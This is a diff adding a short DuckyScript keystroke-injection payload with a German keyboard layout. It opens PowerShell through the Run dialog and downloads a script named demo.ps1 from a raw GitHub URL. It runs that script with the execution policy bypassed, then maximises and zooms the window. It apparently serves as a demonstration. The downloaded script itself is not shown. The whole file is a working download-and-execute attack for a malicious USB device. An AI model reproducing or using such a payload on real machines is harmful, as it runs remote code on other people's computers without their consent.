@@ -1,0 +1,24 @@
+DUCKY_LANG DE
+GUI r
+DELAY 700
+STRING powershell.exe
+ENTER
+DELAY 2000
+STRING iwr https://raw.githubusercontent.com/synedra-information-technologies/tmp-public/refs/heads/main/demo.ps1 -OutFile ./demo.ps1
+DELAY 2000
+ENTER
+DELAY 700
+STRING powershell.exe -NoProfile -NoExit -ExecutionPolicy Bypass -File ./demo.ps1
+ENTER
+DELAY 700
+F11
+DELAY 700
+CTRL +
+DELAY 200
+CTRL +
+DELAY 200
+CTRL +
+DELAY 200
+CTRL +
+DELAY 200
+CTRL +
